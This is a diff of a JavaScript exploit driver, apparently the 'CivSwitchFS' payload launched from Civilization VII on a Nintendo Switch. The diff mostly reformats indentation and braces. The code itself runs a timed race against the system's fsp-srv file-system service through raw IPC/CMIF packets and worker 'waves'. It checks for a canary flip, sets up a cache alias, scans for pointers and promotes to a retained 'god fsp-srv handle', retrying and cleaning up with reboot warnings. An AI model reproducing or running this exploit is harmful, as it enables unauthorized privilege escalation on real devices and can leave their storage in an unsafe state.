@@ -10,35 +10,35 @@ import {createFspIdentityConfig, VERBOSE_LOGGING} from "./core/config.mjs";
 // dropped this hook once: the record was written and never read.
 import {loadRecordedSchedule} from "./core/timing-slot.mjs";
 import {
-  borrowRawThreadScheduling,
-  openFspSessions,
-  createScratchTree,
-  openStorageAndClones,
-  openTriggerHandles,
-  allocatePacketBuffers,
-  buildIpcRequests,
-  checkPathPair,
-  applyCmifContexts,
-  prepareWaveInfrastructure
+    borrowRawThreadScheduling,
+    openFspSessions,
+    createScratchTree,
+    openStorageAndClones,
+    openTriggerHandles,
+    allocatePacketBuffers,
+    buildIpcRequests,
+    checkPathPair,
+    applyCmifContexts,
+    prepareWaveInfrastructure
 } from "./core/steps/setup.mjs";
 import {
     runControlWaveLoop,
     WINDOW_RATE_THRESHOLD
 } from "./core/steps/campaign.mjs";
 import {
-  preparePostCanaryCandidate,
-  installCacheAlias
+    preparePostCanaryCandidate,
+    installCacheAlias
 } from "./core/steps/alias.mjs";
 import {
-  prepareReleaseNeighbors,
-  captureReleaseBaseline,
-  releaseNeighborsAndFindPointers,
-  qualifyAddressPlan
+    prepareReleaseNeighbors,
+    captureReleaseBaseline,
+    releaseNeighborsAndFindPointers,
+    qualifyAddressPlan
 } from "./core/steps/discovery.mjs";
 import {
-  retireCandidateCacheAndClose,
-  cleanupScratchAndHandles,
-  formatUnsafeState
+    retireCandidateCacheAndClose,
+    cleanupScratchAndHandles,
+    formatUnsafeState
 } from "./core/steps/cleanup.mjs";
 import {createFspIdentityHelpers} from "./core/helpers/index.mjs";
 import {runPromotionStep} from "./core/promotion.mjs";
@@ -104,8 +104,10 @@ const NOT_FOUND = 0x202;
 export async function run() {
     const ui = typeof installAutoloaderUI === "function"
         ? installAutoloaderUI() : null;
-    if (!ui)
+
+    if (!ui) {
         throw new Error("autoloader panel unavailable: cannot report progress");
+    }
 
     // The build's own label, so a log says which payload produced it.
     await log("CivSwitchFS payload: " +
@@ -122,16 +124,14 @@ export async function run() {
     // hint why. Refuse instead of pretending to try.
     if (globalThis.__AUTOLOADER_FS_DONE__ === true) {
         await log("\u0012:This game session already ran the autoloader. " +
-            "Restart Civ7 before another run: the elevated handle it left " +
-            "open changes the heap the race is calibrated against.");
+            "Restart Civ7 before another run: the elevated handle it left " + "open changes the heap the race is calibrated against.");
         return;
     }
 
     const defaultTimingConfig = createFspIdentityConfig();
     const experimentMode = defaultTimingConfig.CANARY_BENCH_MODE === true;
 
-    const previousVerboseLogging = setVerboseLogging(
-        VERBOSE_LOGGING || experimentMode);
+    const previousVerboseLogging = setVerboseLogging(VERBOSE_LOGGING || experimentMode);
     const runControl = {
         stopRequested: false,
         stopLogPromise: Promise.resolve(),
@@ -160,10 +160,12 @@ export async function run() {
                     : "Normal logging enabled.");
             },
             onStop() {
-                if (runControl.stopRequested) return;
+                if (runControl.stopRequested) {
+                    return;
+                }
+
                 runControl.stopRequested = true;
-                runControl.stopLogPromise = log(
-                    "B/cancel pressed: stop requested. The current wave, if any, will finish; " +
+                runControl.stopLogPromise = log("B/cancel pressed: stop requested. The current wave, if any, will finish; " +
                     "no further waves or attempts will launch.")
                     .catch(() => {});
             }
@@ -179,6 +181,7 @@ export async function run() {
         // one. Missing or invalid records leave the built-in table in place.
         try {
             const recorded = await loadRecordedSchedule();
+
             if (recorded && recorded.schedule) {
                 timingSchedule = {
                     roleDelays: recorded.schedule.roleDelays.slice(),
@@ -195,22 +198,28 @@ export async function run() {
 
         // One clean line. The old four-line banner became a single line of
         // "======" after the panel collapsed newlines, and read as noise.
-        await log("CivSwitchFS (no RPC) by Nerisma. Thanks to Slapah, " +
-            "Pepsipu, Kurumuz and Alula.");
+        await log("CivSwitchFS (no RPC) by Nerisma. Thanks to Slapah, " + "Pepsipu, Kurumuz and Alula.");
         // No startup verbosity banner. Debug mode is announced by the
         // stage-two payload itself; Y still toggles verbose emission at runtime.
         await log("Using " + timingSource + ".");
         for (let attempt = 1; attempt <= attemptLimit; attempt++) {
-            if (runControl.stopRequested) return;
-            await log("======== ATTEMPT " + attempt + " ========");
-            if (usePreReservation) {
-                await log("Retrying with the reservation group opened before " +
-                    "candidate storage.");
+            if (runControl.stopRequested) {
+                return;
             }
-            if (runControl.stopRequested) return;
+
+            await log("======== ATTEMPT " + attempt + " ========");
+
+            if (usePreReservation) {
+                await log("Retrying with the reservation group opened before " + "candidate storage.");
+            }
+
+            if (runControl.stopRequested) {
+                return;
+            }
+
             runControl.currentAttempt = attempt;
             const result = await runTrackedAttempt(usePreReservation,
-                runControl, timingSchedule);
+                                                   runControl, timingSchedule);
             positiveAttemptsTotal += result.positiveAttempts || 0;
             positiveWindowsTotal += result.positiveWindows || 0;
             qualifiedCanaryFlipsTotal += result.qualifiedCanaryFlips || 0;
@@ -224,6 +233,7 @@ export async function run() {
                 if (result.promotionRestored && result.safeToRetry) {
                     await log("Attempt complete.");
                 }
+
                 await logSafeRestartStatus(result);
                 return;
             }
@@ -236,6 +246,7 @@ export async function run() {
                 (result.retryWithPreReservation &&
                     !preReservationFallbackUsed &&
                     attempt < MAX_TOTAL_ATTEMPTS);
+
             if (result.nextTimingSchedule && anotherAttemptWillRun) {
                 timingSchedule = {
                     roleDelays: result.nextTimingSchedule.roleDelays.slice(),
@@ -253,22 +264,20 @@ export async function run() {
                 attempt < MAX_TOTAL_ATTEMPTS) {
                 preReservationFallbackUsed = true;
                 usePreReservation = true;
+
                 if (attempt === attemptLimit &&
                     attempt < MAX_TOTAL_ATTEMPTS) {
                     attemptLimit = attempt + 1;
-                    await log("Adding one attempt to test the alternate " +
-                        "candidate allocation order.");
+                    await log("Adding one attempt to test the alternate " + "candidate allocation order.");
                 }
-                await log("Cleanup was verified. The next attempt will open " +
-                    "the reservation group before candidate storage.");
+
+                await log("Cleanup was verified. The next attempt will open " + "the reservation group before candidate storage.");
             } else if (result.retryWithPreReservation &&
                 !preReservationFallbackUsed) {
-                await log("The hard attempt limit was reached; the alternate " +
-                    "candidate allocation order was not tested.");
+                await log("The hard attempt limit was reached; the alternate " + "candidate allocation order was not tested.");
             } else if (usePreReservation && result.preReservationTested) {
                 usePreReservation = false;
-                await log("The reservation-first candidate attempt finished; " +
-                    "later attempts will use the default order.");
+                await log("The reservation-first candidate attempt finished; " + "later attempts will use the default order.");
             }
 
             if (attempt === attemptLimit) {
@@ -307,22 +316,23 @@ export async function run() {
         await waitMs(0);
         try {
             await runControl.verbosityLogPromise;
-            if (runControl.stopRequested)
+
+            if (runControl.stopRequested) {
                 await runControl.stopLogPromise;
+            }
         } finally {
             inputControls?.clearRunActions?.();
             inputControls?.dispose?.();
             setVerboseLogging(previousVerboseLogging);
             try {
                 let finalSummary = null;
+
                 if (experimentMode) {
-                    finalSummary = formatCanaryFlipSummary(
-                        qualifiedCanaryFlipsTotal, positiveAttemptsTotal);
+                    finalSummary = formatCanaryFlipSummary(qualifiedCanaryFlipsTotal, positiveAttemptsTotal);
                 }
 
-                await flushDeferredWaveLogLines(
-                    runControl.deferredWaveLogLines,
-                    finalSummary);
+                await flushDeferredWaveLogLines(runControl.deferredWaveLogLines,
+                                                finalSummary);
             } catch (error) {
                 try {
                     await log("Could not display deferred wave logs: " +
@@ -338,15 +348,13 @@ async function logSafeRestartStatus(result) {
         return;
     }
 
-    await log("STATE IS SAFE TO RESTART - Relaunch the game normally; " +
-        "no hard reboot needed.");
+    await log("STATE IS SAFE TO RESTART - Relaunch the game normally; " + "no hard reboot needed.");
 }
 
 function formatCanaryFlipSummary(qualifiedFlips, positiveWaves) {
     // Controls are excluded, and only flips passing every canary gate count.
     if (!positiveWaves) {
-        return "CANARY FLIP SUMMARY: flips=0 non-flips=0 rate=n/a " +
-            "(no positive waves).";
+        return "CANARY FLIP SUMMARY: flips=0 non-flips=0 rate=n/a " + "(no positive waves).";
     }
 
     const nonFlips = positiveWaves - qualifiedFlips;
@@ -357,13 +365,17 @@ function formatCanaryFlipSummary(qualifiedFlips, positiveWaves) {
 }
 
 async function beginCleanupLog(attemptState) {
-    if (attemptState.cleanupLogStarted) return;
+    if (attemptState.cleanupLogStarted) {
+        return;
+    }
+
     attemptState.cleanupLogStarted = true;
     await log("Cleaning up...");
 }
 
 async function flushDeferredWaveLogLines(lines, finalSummary = null) {
     const hasWaveLines = Array.isArray(lines) && lines.length > 0;
+
     if (!hasWaveLines && !finalSummary) {
         return;
     }
@@ -383,17 +395,25 @@ async function flushDeferredWaveLogLines(lines, finalSummary = null) {
     if (finalSummary) {
         void log(finalSummary);
     }
+
     await log("Log display done");
 }
 
 function reportAddressProgress(message) {
-    if (typeof message !== "string") return Promise.resolve();
+    if (typeof message !== "string") {
+        return Promise.resolve();
+    }
 
     const concisePrefix = "ADDRESS_SCAN:";
-    if (message.startsWith(concisePrefix))
+
+    if (message.startsWith(concisePrefix)) {
         return log(message.slice(concisePrefix.length).trim());
-    if (message.startsWith("FSP root capture and scan in progress:"))
+    }
+
+    if (message.startsWith("FSP root capture and scan in progress:")) {
         return log("FSP root identity scan is halfway complete.");
+    }
+
     return Promise.resolve();
 }
 
@@ -403,7 +423,7 @@ function reportAddressProgress(message) {
 // ---------------------------------------------------------------------------
 
 async function runTrackedAttempt(usePreReservation = false,
-    runControl = null, timingSchedule = null) {
+                                 runControl = null, timingSchedule = null) {
     const attemptState = {
         usePreReservation: usePreReservation === true,
         preReservationTested: false,
@@ -442,6 +462,7 @@ async function runTrackedAttempt(usePreReservation = false,
     };
 
     const tracker = beginAllocationTracking();
+
     if (!tracker) {
         await log("Could not start an attempt. Stopping.");
         return attemptState;
@@ -528,14 +549,12 @@ async function runTrackedAttempt(usePreReservation = false,
         // The cache readback is a separate requirement: a clean entry avoids
         // the dirty-flush hazard, but does not prove a fresh storage handle
         // can no longer observe the alias.
-        await log("STATE IS SAFE TO RESTART - Relaunch the game normally; " +
-            "no hard reboot needed.");
+        await log("STATE IS SAFE TO RESTART - Relaunch the game normally; " + "no hard reboot needed.");
     } else if (!(attemptState.retainedEndpointActive &&
             !attemptState.cacheRetirementVerified)) {
         // No dedicated verdict fires for this ending: keep the explicit
         // unknown-state instruction instead of a vague cleanup note.
-        await log("STATE IS UNKNOWN - hard reboot now " +
-            "(hold Power for 15 seconds).");
+        await log("STATE IS UNKNOWN - hard reboot now " + "(hold Power for 15 seconds).");
     }
 
     // The promotion-retained path keeps the endpoint on purpose, so an
@@ -543,24 +562,23 @@ async function runTrackedAttempt(usePreReservation = false,
     if (!attemptState.promotionRetained &&
         attemptState.retainedEndpointActive &&
         !attemptState.cacheRetirementVerified) {
-        await log(formatUnsafeState(
-            "Retained endpoint is active and cache retirement failed."));
+        await log(formatUnsafeState("Retained endpoint is active and cache retirement failed."));
     }
 
-    if (executionError)
+    if (executionError) {
         await verboseLog("Attempt ended after an error; retry checks are incomplete.");
+    }
 
-    const completedWithCleanSession = Boolean(
-        !executionError &&
+    const completedWithCleanSession = Boolean(!executionError &&
         attemptState.permissionProven &&
         attemptState.promotionRetained &&
         attemptState.lightCleanupVerified &&
         attemptState.holeCleanupVerified &&
         trackingEnded);
+
     if (completedWithCleanSession) {
         await log("You just Civ Sevened your machine, congrats");
-        await log("Cleanup verified: the god fsp-srv handle and its " +
-            "storage remain.");
+        await log("Cleanup verified: the god fsp-srv handle and its " + "storage remain.");
     }
 
     return attemptState;
@@ -572,16 +590,18 @@ async function runTrackedAttempt(usePreReservation = false,
 // ---------------------------------------------------------------------------
 
 async function runPayload(attemptState, runControl = null,
-    timingSchedule = null) {
+                          timingSchedule = null) {
     const config = createFspIdentityConfig();
+
     if (timingSchedule &&
         timingSchedule.roleDelays?.length === config.roleDelays.length &&
         timingSchedule.guardDelays?.length === config.guardDelays.length) {
         config.roleDelays.splice(0, config.roleDelays.length,
-            ...timingSchedule.roleDelays);
+                                 ...timingSchedule.roleDelays);
         config.guardDelays.splice(0, config.guardDelays.length,
-            ...timingSchedule.guardDelays);
+                                  ...timingSchedule.guardDelays);
     }
+
     const helpers = createFspIdentityHelpers({
         optimizeRootCandidateScan: true,
         collectRootScanTiming: true
@@ -598,14 +618,17 @@ async function runPayload(attemptState, runControl = null,
     await log("Preparing file-system access and save data...");
 
     const schedulingResult = await borrowRawThreadScheduling();
+
     if (!schedulingResult?.ok) {
         await log("Could not prepare worker scheduling.");
         await verboseLog(formatFailureSuffix(schedulingResult));
         return;
     }
+
     const {rawScheduling} = schedulingResult;
 
     const sessionSetup = await openFspSessions({helpers});
+
     if (!sessionSetup?.ok) {
         await log("Could not open the required file systems.");
         await verboseLog(formatFailureSuffix(sessionSetup));
@@ -637,6 +660,7 @@ async function runPayload(attemptState, runControl = null,
         temporaryHandle: handles.temporaryHandle,
         handleResources: handles
     });
+
     if (!scratch?.ok) {
         await log("Could not prepare temporary save data.");
         await verboseLog(formatFailureSuffix(scratch));
@@ -657,295 +681,305 @@ async function runPayload(attemptState, runControl = null,
         attemptState.workersQuiesced = false;
         const cleanupOptions = {...options,
             dirtyFileSize: config.DIRTY_FILE_SIZE,
-            candidateCacheNeedsRetirement: Boolean(
-                options.candidateCacheNeedsRetirement ||
+            candidateCacheNeedsRetirement: Boolean(options.candidateCacheNeedsRetirement ||
                 attemptState.candidateCacheRetirementRequired)};
         const result = await performStopAndCleanup(cleanupOptions);
         recordCleanupState(attemptState, result, cleanupOptions.workerStateSafe,
-            Boolean(cleanupOptions.candidateCacheNeedsRetirement ||
+                           Boolean(cleanupOptions.candidateCacheNeedsRetirement ||
                 cleanupOptions.addressCopy?.candidateCacheNeedsRetirement));
         return result;
     };
 
     try {
 
-    // -- Phase 2: storage handles and clones ----------------------------
+        // -- Phase 2: storage handles and clones ----------------------------
 
-    const storageSetup = await openStorageAndClones({
-        helpers, SCRATCH_DIR: scratch.SCRATCH_DIR,
-        rootSession: handles.rootSession,
-        savedHandle: handles.savedHandle,
-        handleResources: handles
-    });
-    if (!storageSetup?.ok) {
-        cleanupAttempted = true;
-        await log("Could not prepare storage access.");
-        await verboseLog(formatFailureSuffix(storageSetup));
-        return;
-    }
-    handles = {...handles, ...storageSetup};
+        const storageSetup = await openStorageAndClones({
+            helpers, SCRATCH_DIR: scratch.SCRATCH_DIR,
+            rootSession: handles.rootSession,
+            savedHandle: handles.savedHandle,
+            handleResources: handles
+        });
 
-    const triggerSetup = await openTriggerHandles({
-        helpers, SCRATCH_DIR: scratch.SCRATCH_DIR,
-        savedHandle: handles.savedHandle,
-        temporaryHandle: handles.temporaryHandle,
-        handleResources: handles
-    });
-    if (!triggerSetup?.ok) {
-        cleanupAttempted = true;
-        await log("Could not prepare file handles.");
-        await verboseLog(formatFailureSuffix(triggerSetup));
-        return;
-    }
-    handles = {...handles, ...triggerSetup};
+        if (!storageSetup?.ok) {
+            cleanupAttempted = true;
+            await log("Could not prepare storage access.");
+            await verboseLog(formatFailureSuffix(storageSetup));
+            return;
+        }
 
-    await log("File-system access and save data are ready.");
+        handles = {...handles, ...storageSetup};
 
-    // -- Phase 3: IPC requests and workers ------------------------------
+        const triggerSetup = await openTriggerHandles({
+            helpers, SCRATCH_DIR: scratch.SCRATCH_DIR,
+            savedHandle: handles.savedHandle,
+            temporaryHandle: handles.temporaryHandle,
+            handleResources: handles
+        });
 
-    await log("Preparing workers...");
+        if (!triggerSetup?.ok) {
+            cleanupAttempted = true;
+            await log("Could not prepare file handles.");
+            await verboseLog(formatFailureSuffix(triggerSetup));
+            return;
+        }
 
-    const buffers = allocatePacketBuffers({
-        config, SCRATCH_DIR: scratch.SCRATCH_DIR,
-        canaryPath: scratch.canaryPath
-    });
-    if (!buffers?.ok) {
-        await log("Could not prepare worker buffers.");
-        return;
-    }
-    const renamePathBuffers = {
-        fillerSource: {address: buffers.fillerBuf0, size: 16,
-            expected: buffers.fillerSrc},
-        fillerDestination: {address: buffers.fillerBuf1, size: 0x7F0,
-            expected: buffers.fillerDst},
-        guardSource: {address: buffers.guardBuf0, size: 0x301,
-            expected: buffers.guardPath},
-        guardDestination: {address: buffers.guardBuf1, size: 0x301,
-            expected: buffers.guardPathC}
-    };
+        handles = {...handles, ...triggerSetup};
 
-    const packets = buildIpcRequests({
-        config,
-        canaryBufMem: buffers.canaryBufMem,
-        canaryPath: scratch.canaryPath,
-        fillerBuf0: buffers.fillerBuf0,
-        fillerBuf1: buffers.fillerBuf1,
-        fragmentBufs: buffers.fragmentBufs,
-        guardBuf0: buffers.guardBuf0,
-        guardBuf1: buffers.guardBuf1,
-        triggerBuf: buffers.triggerBuf
-    });
-    if (!packets?.ok) {
-        await log("Could not prepare worker requests.");
-        return;
-    }
+        await log("File-system access and save data are ready.");
 
-    const pathPair = await checkPathPair({
-        config, helpers, SCRATCH_DIR: scratch.SCRATCH_DIR,
-        fillerDst: buffers.fillerDst, fillerSrc: buffers.fillerSrc,
-        guardPath: buffers.guardPath, guardPathC: buffers.guardPathC,
-        rootSession: handles.rootSession,
-        savedHandle: handles.savedHandle,
-        handleResources: handles
-    });
-    if (!pathPair?.ok) {
-        cleanupAttempted = true;
-        await log("Could not prepare auxiliary storage.");
-        await verboseLog(formatFailureSuffix(pathPair));
-        return;
-    }
-    handles = {...handles, ...pathPair};
+        // -- Phase 3: IPC requests and workers ------------------------------
 
-    const cmifSetup = applyCmifContexts({
-        REQ: packets.REQ, clearPkt: packets.clearPkt,
-        pinPkt: packets.pinPkt, prePkt: packets.prePkt
-    });
-    if (!cmifSetup?.ok) {
-        await log("Could not prepare worker requests.");
-        return;
-    }
+        await log("Preparing workers...");
 
-    const waveInfrastructure = await prepareWaveInfrastructure({
-        config, helpers, REQ: packets.REQ,
-        clearPkt: packets.clearPkt, pinPkt: packets.pinPkt,
-        prePkt: packets.prePkt, rootClones: handles.rootClones,
-        saveClones: handles.saveClones,
-        rootSession: handles.rootSession,
-        storageHandle: handles.storageHandle,
-        triggerBuf: buffers.triggerBuf,
-        triggerHandle: handles.triggerHandle
-    });
-    if (!waveInfrastructure?.ok) {
-        await log("Could not start the workers.");
-        return;
-    }
+        const buffers = allocatePacketBuffers({
+            config, SCRATCH_DIR: scratch.SCRATCH_DIR,
+            canaryPath: scratch.canaryPath
+        });
 
-    await log("Workers are ready.");
+        if (!buffers?.ok) {
+            await log("Could not prepare worker buffers.");
+            return;
+        }
 
-    // -- Phase 4: canary attempt -----------------------------------------
-
-    await log("Checking the canary window...");
-    cleanupWorkerStateSafe = false;
-
-    const control = await runControlWaveLoop({
-        config, helpers, REQ: packets.REQ,
-        dirtyFilePath: scratch.dirtyFilePath,
-        extentTriggerHandle: handles.extentTriggerHandle,
-        gates: waveInfrastructure.gates,
-        pinHandle: handles.pinHandle,
-        pinPkt: packets.pinPkt, pktBuf: pktBuf,
-        rawScheduling, rootSession: handles.rootSession,
-        savedHandle: handles.savedHandle,
-        sendIndices: waveInfrastructure.sendIndices,
-        triggerHandle: handles.triggerHandle,
-        waveData: waveInfrastructure.waveData,
-        waveExtra: waveInfrastructure.waveExtra,
-        workerResources: waveInfrastructure.workerResources,
-        SCRATCH_DIR: scratch.SCRATCH_DIR,
-        abortControlCanonical: scratch.abortControlCanonical,
-        canaryPath: scratch.canaryPath,
-        clearPkt: packets.clearPkt,
-        clearSendIndex: waveInfrastructure.clearSendIndex,
-        extentTotal: buffers.extentTotal,
-        fragmentBufs: buffers.fragmentBufs,
-        prePkt: packets.prePkt,
-        preSendIndex: waveInfrastructure.preSendIndex,
-        pinSendIndex: waveInfrastructure.pinSendIndex,
-        segments: scratch.segments,
-        selectedDir: scratch.selectedDir,
-        setupPath: scratch.setupPath, setupPkt: scratch.setupPkt,
-        triggerBuf: buffers.triggerBuf,
-        renamePathBuffers,
-        shouldStop: () => runControl?.stopRequested === true,
-        deferredVerboseLines: runControl?.deferredWaveLogLines,
-        attemptNumber: runControl?.currentAttempt
-    });
-
-    // The schedule that flipped the canary is the one worth starting from on
-    // the next boot. It is the one this attempt ran with (applied to config by
-    // runPayload), not control.timingSchedule: that field is the *next*
-    // adjustment and is only set when the canary did NOT flip. Reading it here
-    // recorded nothing on a successful run.
-    if (control?.canaryQualified && timingSchedule)
-        globalThis.__AUTOLOADER_WIN_SCHEDULE = {
-            roleDelays: timingSchedule.roleDelays.slice(),
-            guardDelays: timingSchedule.guardDelays.slice()
+        const renamePathBuffers = {
+            fillerSource: {address: buffers.fillerBuf0, size: 16,
+                expected: buffers.fillerSrc},
+            fillerDestination: {address: buffers.fillerBuf1, size: 0x7F0,
+                expected: buffers.fillerDst},
+            guardSource: {address: buffers.guardBuf0, size: 0x301,
+                expected: buffers.guardPath},
+            guardDestination: {address: buffers.guardBuf1, size: 0x301,
+                expected: buffers.guardPathC}
         };
 
-    cleanupWorkerStateSafe = control?.workerStateSafe === true;
-    attemptState.stoppedByUser = control?.stoppedByUser === true;
-    attemptState.positiveAttempts = control?.positiveAttempts || 0;
-    attemptState.positiveWindows = control?.positiveWindows || 0;
-    attemptState.qualifiedCanaryFlips =
-        control?.positiveQualifiedFlips || 0;
-    if (control?.timingAdjustment) {
-        attemptState.timingAdjustment = control.timingAdjustment;
-        attemptState.nextTimingSchedule = control.timingSchedule;
-    }
-    let canaryStageMessage;
-    if (control?.stoppedByUser) {
-        canaryStageMessage = "Stopped by user after the current wave; no further waves will launch.";
-    } else if (control?.canaryQualified) {
-        canaryStageMessage = "CANARY FLIPPED";
-    } else if (control?.positiveWindows) {
-        canaryStageMessage = "Canary did not flip.";
-    } else {
-        canaryStageMessage = "No valid canary window was found.";
-    }
-
-    await log(canaryStageMessage);
-    await verboseLog(formatCanaryResult(control, config));
-    handles = {...handles, pinHandle: control?.pinHandle || handles.pinHandle};
-
-    if (control?.stoppedByUser) {
-        await stopAndCleanup({
-            reason: "Stopped by user after the current wave; skipping later phases.",
-            scratch, handles, helpers,
-            workerStateSafe: control?.workerStateSafe === true
+        const packets = buildIpcRequests({
+            config,
+            canaryBufMem: buffers.canaryBufMem,
+            canaryPath: scratch.canaryPath,
+            fillerBuf0: buffers.fillerBuf0,
+            fillerBuf1: buffers.fillerBuf1,
+            fragmentBufs: buffers.fragmentBufs,
+            guardBuf0: buffers.guardBuf0,
+            guardBuf1: buffers.guardBuf1,
+            triggerBuf: buffers.triggerBuf
         });
-        return;
-    }
 
-    if (!control?.ok) {
-        await stopAndCleanup({
-            reason: "Canary attempt stopped before qualification; " +
-                "skipping later phases.",
-            scratch, handles, helpers,
-            workerStateSafe: control?.workerStateSafe === true
+        if (!packets?.ok) {
+            await log("Could not prepare worker requests.");
+            return;
+        }
+
+        const pathPair = await checkPathPair({
+            config, helpers, SCRATCH_DIR: scratch.SCRATCH_DIR,
+            fillerDst: buffers.fillerDst, fillerSrc: buffers.fillerSrc,
+            guardPath: buffers.guardPath, guardPathC: buffers.guardPathC,
+            rootSession: handles.rootSession,
+            savedHandle: handles.savedHandle,
+            handleResources: handles
         });
-        return;
-    }
 
-    if (config.CANARY_BENCH_MODE && control.canaryQualified === true) {
-        await log("CANARY BENCH: qualified flip achieved; " +
-            "skipping candidate storage, alias and promotion for this " +
-            "attempt.");
-        await stopAndCleanup({
-            reason: "Canary bench mode; qualified flip achieved; " +
-                "skipping candidate storage, cache alias and promotion.",
-            scratch, handles, helpers,
-            workerStateSafe: control.workerStateSafe
+        if (!pathPair?.ok) {
+            cleanupAttempted = true;
+            await log("Could not prepare auxiliary storage.");
+            await verboseLog(formatFailureSuffix(pathPair));
+            return;
+        }
+
+        handles = {...handles, ...pathPair};
+
+        const cmifSetup = applyCmifContexts({
+            REQ: packets.REQ, clearPkt: packets.clearPkt,
+            pinPkt: packets.pinPkt, prePkt: packets.prePkt
         });
-        return;
-    }
 
-    if (control.canaryQualified !== true) {
-        await stopAndCleanup({
-            reason: "Canary did not flip; skipping candidate storage, " +
+        if (!cmifSetup?.ok) {
+            await log("Could not prepare worker requests.");
+            return;
+        }
+
+        const waveInfrastructure = await prepareWaveInfrastructure({
+            config, helpers, REQ: packets.REQ,
+            clearPkt: packets.clearPkt, pinPkt: packets.pinPkt,
+            prePkt: packets.prePkt, rootClones: handles.rootClones,
+            saveClones: handles.saveClones,
+            rootSession: handles.rootSession,
+            storageHandle: handles.storageHandle,
+            triggerBuf: buffers.triggerBuf,
+            triggerHandle: handles.triggerHandle
+        });
+
+        if (!waveInfrastructure?.ok) {
+            await log("Could not start the workers.");
+            return;
+        }
+
+        await log("Workers are ready.");
+
+        // -- Phase 4: canary attempt -----------------------------------------
+
+        await log("Checking the canary window...");
+        cleanupWorkerStateSafe = false;
+
+        const control = await runControlWaveLoop({
+            config, helpers, REQ: packets.REQ,
+            dirtyFilePath: scratch.dirtyFilePath,
+            extentTriggerHandle: handles.extentTriggerHandle,
+            gates: waveInfrastructure.gates,
+            pinHandle: handles.pinHandle,
+            pinPkt: packets.pinPkt, pktBuf: pktBuf,
+            rawScheduling, rootSession: handles.rootSession,
+            savedHandle: handles.savedHandle,
+            sendIndices: waveInfrastructure.sendIndices,
+            triggerHandle: handles.triggerHandle,
+            waveData: waveInfrastructure.waveData,
+            waveExtra: waveInfrastructure.waveExtra,
+            workerResources: waveInfrastructure.workerResources,
+            SCRATCH_DIR: scratch.SCRATCH_DIR,
+            abortControlCanonical: scratch.abortControlCanonical,
+            canaryPath: scratch.canaryPath,
+            clearPkt: packets.clearPkt,
+            clearSendIndex: waveInfrastructure.clearSendIndex,
+            extentTotal: buffers.extentTotal,
+            fragmentBufs: buffers.fragmentBufs,
+            prePkt: packets.prePkt,
+            preSendIndex: waveInfrastructure.preSendIndex,
+            pinSendIndex: waveInfrastructure.pinSendIndex,
+            segments: scratch.segments,
+            selectedDir: scratch.selectedDir,
+            setupPath: scratch.setupPath, setupPkt: scratch.setupPkt,
+            triggerBuf: buffers.triggerBuf,
+            renamePathBuffers,
+            shouldStop: () => runControl?.stopRequested === true,
+            deferredVerboseLines: runControl?.deferredWaveLogLines,
+            attemptNumber: runControl?.currentAttempt
+        });
+
+        // The schedule that flipped the canary is the one worth starting from on
+        // the next boot. It is the one this attempt ran with (applied to config by
+        // runPayload), not control.timingSchedule: that field is the *next*
+        // adjustment and is only set when the canary did NOT flip. Reading it here
+        // recorded nothing on a successful run.
+        if (control?.canaryQualified && timingSchedule) {
+            globalThis.__AUTOLOADER_WIN_SCHEDULE = {
+                roleDelays: timingSchedule.roleDelays.slice(),
+                guardDelays: timingSchedule.guardDelays.slice()
+            };
+        }
+
+        cleanupWorkerStateSafe = control?.workerStateSafe === true;
+        attemptState.stoppedByUser = control?.stoppedByUser === true;
+        attemptState.positiveAttempts = control?.positiveAttempts || 0;
+        attemptState.positiveWindows = control?.positiveWindows || 0;
+        attemptState.qualifiedCanaryFlips =
+            control?.positiveQualifiedFlips || 0;
+
+        if (control?.timingAdjustment) {
+            attemptState.timingAdjustment = control.timingAdjustment;
+            attemptState.nextTimingSchedule = control.timingSchedule;
+        }
+
+        let canaryStageMessage;
+
+        if (control?.stoppedByUser) {
+            canaryStageMessage = "Stopped by user after the current wave; no further waves will launch.";
+        } else if (control?.canaryQualified) {
+            canaryStageMessage = "CANARY FLIPPED";
+        } else if (control?.positiveWindows) {
+            canaryStageMessage = "Canary did not flip.";
+        } else {
+            canaryStageMessage = "No valid canary window was found.";
+        }
+
+        await log(canaryStageMessage);
+        await verboseLog(formatCanaryResult(control, config));
+        handles = {...handles, pinHandle: control?.pinHandle || handles.pinHandle};
+
+        if (control?.stoppedByUser) {
+            await stopAndCleanup({
+                reason: "Stopped by user after the current wave; skipping later phases.",
+                scratch, handles, helpers,
+                workerStateSafe: control?.workerStateSafe === true
+            });
+            return;
+        }
+
+        if (!control?.ok) {
+            await stopAndCleanup({
+                reason: "Canary attempt stopped before qualification; " + "skipping later phases.",
+                scratch, handles, helpers,
+                workerStateSafe: control?.workerStateSafe === true
+            });
+            return;
+        }
+
+        if (config.CANARY_BENCH_MODE && control.canaryQualified === true) {
+            await log("CANARY BENCH: qualified flip achieved; " + "skipping candidate storage, alias and promotion for this " + "attempt.");
+            await stopAndCleanup({
+                reason: "Canary bench mode; qualified flip achieved; " + "skipping candidate storage, cache alias and promotion.",
+                scratch, handles, helpers,
+                workerStateSafe: control.workerStateSafe
+            });
+            return;
+        }
+
+        if (control.canaryQualified !== true) {
+            await stopAndCleanup({
+                reason: "Canary did not flip; skipping candidate storage, " +
                 "cache alias, heap scan, address qualification and promotion.",
-            scratch, handles, helpers,
-            workerStateSafe: control.workerStateSafe
+                scratch, handles, helpers,
+                workerStateSafe: control.workerStateSafe
+            });
+            return;
+        }
+
+        // -- Phase 5: candidate storage -------------------------------------
+
+        await log("Preparing candidate storage...");
+
+        const candidateSetup = await preparePostCanaryCandidate({
+            config, helpers, canaryQualified: control.canaryQualified,
+            pktBuf: pktBuf,
+            rootSession: handles.rootSession,
+            storageHandle: handles.storageHandle,
+            workerStateSafe: control.workerStateSafe,
+            usePreReservation: attemptState.usePreReservation
         });
-        return;
-    }
+        attemptState.preReservationTested =
+            attemptState.usePreReservation === true;
 
-    // -- Phase 5: candidate storage -------------------------------------
-
-    await log("Preparing candidate storage...");
-
-    const candidateSetup = await preparePostCanaryCandidate({
-        config, helpers, canaryQualified: control.canaryQualified,
-        pktBuf: pktBuf,
-        rootSession: handles.rootSession,
-        storageHandle: handles.storageHandle,
-        workerStateSafe: control.workerStateSafe,
-        usePreReservation: attemptState.usePreReservation
-    });
-    attemptState.preReservationTested =
-        attemptState.usePreReservation === true;
-
-    if (candidateSetup?.candidateHandle && candidateSetup?.primeHex &&
+        if (candidateSetup?.candidateHandle && candidateSetup?.primeHex &&
         !candidateSetup?.failureReason) {
-        await log("CANDIDATE STORAGE IS READY");
-    } else if (candidateSetup?.candidateHandle && candidateSetup?.primeHex) {
-        await log("Candidate storage verification failed.");
-    } else {
-        await log("Candidate storage is unavailable.");
-    }
